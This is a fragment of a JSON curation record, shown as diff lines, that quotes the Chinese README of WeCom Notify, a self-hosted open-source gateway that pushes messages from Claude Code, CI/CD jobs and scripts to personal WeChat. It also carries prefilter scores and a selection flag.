+  "body": "企业微信推送与微信通知网关（Server酱 / PushPlus 开源替代）— Claude Code / AI Agent 一条 HTTP 发消息直达个人微信 | Self-hosted WeCom / WeChat notification & push gateway\n\nREADME 節錄： # WeCom Notify (`wechat-notify-agent`) **免费开源的企业微信推送与个人微信通知网关（Server酱 / PushPlus 自托管替代）—— 一条 HTTP 请求，让 AI Agent 与自动化脚本的消息推送直达个人微信** *Self-hosted WeCom / WeChat notification & push gateway via a single HTTP call — built for Claude Code, Codex, Cursor, AI agents, CI/CD, Python scripts, and alerts.* 在线体验 · 适用场景 · 界面预览 · Docker 一键自托管 · AI Agent 接入 · API 速查 · 常见问题 --- AI Agent 跑完长任务、模型训练结束、CI/CD 完成部署、服务器触发告警或业务工单催办，结果往往散落在终端和各个后台里。**WeCom Notify** 借由企业微信官方通道（无需公众号，个人免营业执照即可免费注册），把「配置一次企业微信应用」封装成开箱即用的企业微信通知与微信消息推送网关： - 填一次企业微信应用凭据（或群机器人 Webhook），拿一把 `wk_live_` API Key； - 之后任何能发 HTTP 请求的工具（Claude Code、Cursor、Codex、OpenClaw、Python 脚本、GitHub Actions、定时任务、监控告警与业务 Webhook），一条 `curl` 就能把结果**免费、可靠地弹窗到个人微信**； - **完全免费开源（MIT）**：支持一条 `docker compose up -d` 私有自托管，也提供免部署的 **公益体验站 botcall.me**。 --- ## 适用场景 - **AI 编程 / Claude Code 微信通知**：配合 Claude Code（`Stop` / `Notification` Hook）、Cursor、Codex、OpenClaw 等 AI Agent，长任务跑完、测试通过或等待人工确认时即时发送个人微信通知。 - **Server酱 / PushPlus 免费开源自托管替代**：不受每日免费条数限制，无需依赖第三方转发，个人免费开通企业微信并通过「微信插件」免公众号直达个人微信。 - **深度学习训练与定时脚本通知**：PyTorch / LLM 模型训练结束或异常报错、Python 爬虫、crontab、青龙面板 / NAS 定时任务，用几行标准库代码或 `curl` 即可推送结果。 - **CI/CD 部署回执与服务器监控告警**：GitHub Actions / GitLab CI 发布通知、VPS / 服务状态告警、工单催办与业务 Webhook 统一转发到个人微信或企业微信群。 - **多项目企业微信推送统一网关**：集中加密保管 Secret、跨 Worker 串行复用 `access_token`、统一固定出口 IP 避免反复折腾 `errcode 60020`（企业可信 IP），并内置幂等防重与单人限流",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Claude Code／Agent 任务完成微信通知网关，开发工具相关"
+  },
+  "scores": [
+   56,
+   64
+  ],
+  "score": 60,
+  "picked": false,
+  "promptVersion": "118d0780"
+ }
+]
